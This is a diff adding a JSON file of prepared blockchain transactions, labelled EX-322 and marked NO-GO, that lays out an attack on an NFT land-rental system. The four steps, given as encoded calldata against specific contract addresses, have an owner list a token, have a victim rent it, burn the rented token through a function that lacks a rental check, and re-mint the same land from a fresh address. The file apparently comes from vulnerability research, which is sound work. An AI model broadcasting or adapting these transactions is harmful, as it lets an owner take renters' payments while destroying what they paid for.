@@ -1,0 +1,46 @@
+{
+ "generated_at": "2026-12-30T02:55:00Z",
+ "note": "EX-322 NO-GO. Step 2 (victim rent) cannot be authored by attacker and is shown only to document the required counter-party. calldata templates use tokenId=1, price=0.01 ETH/day, 1 day; replace values for other tokens. All 'from' are placeholders. Do not broadcast unless you deliberately want to burn an already-paid rental (not recommended).",
+ "txs": [
+  {
+   "step": 1,
+   "description": "owner lists token for rent (RentalManager.listForRent)",
+   "chainId": 4663,
+   "from": "0xOWNER_PLACEHOLDER",
+   "to": "0xF26Be69a711953bD2bee19B95Fd24aEA0C5603f7",
+   "value": "0",
+   "gasLimit": 120000,
+   "data": "0xa3a76c8b0000000000000000000000000000000000000000000000000000000000000001000000000000000000000000000000000000000000000000002386f26fc100000000000000000000000000000000000000000000000000000000000000000001000000000000000000000000000000000000000000000000000000000000001e"
+  },
+  {
+   "step": 2,
+   "description": "VICTIM rent tx (RentalManager.rent) - third-party counter-party required; attacker cannot author",
+   "chainId": 4663,
+   "from": "0xVICTIM_PLACEHOLDER",
+   "to": "0xF26Be69a711953bD2bee19B95Fd24aEA0C5603f7",
+   "value": "10000000000000000",
+   "gasLimit": 150000,
+   "data": "0xcdabec3200000000000000000000000000000000000000000000000000000000000000010000000000000000000000000000000000000000000000000000000000000001"
+  },
+  {
+   "step": 3,
+   "description": "owner burns actively rented token (PixeldeedNFT.burnForMerge) - missing rental guard; only valid after step 2",
+   "chainId": 4663,
+   "from": "0xOWNER_PLACEHOLDER",
+   "to": "0x36211456E0bAbB51D4Fb5359d0ad71fC79F9C810",
+   "value": "0",
+   "gasLimit": 150000,
+   "data": "0x3e8cd7370000000000000000000000000000000000000000000000000000000000000001"
+  },
+  {
+   "step": 4,
+   "description": "FRESH address re-mints same 20x20 cells (mintPublic) in PublicPhase=4 - restores the land",
+   "chainId": 4663,
+   "from": "0xFRESH_MINTER_PLACEHOLDER",
+   "to": "0x36211456E0bAbB51D4Fb5359d0ad71fC79F9C810",
+   "value": "0",
+   "gasLimit": 180000,
+   "data": "0xbf240e260000000000000000000000000000000000000000000000000000000000000028000000000000000000000000000000000000000000000000000000000000002800000000000000000000000000000000000000000000000000000000000000140000000000000000000000000000000000000000000000000000000000000014"
+  }
+ ]
+}
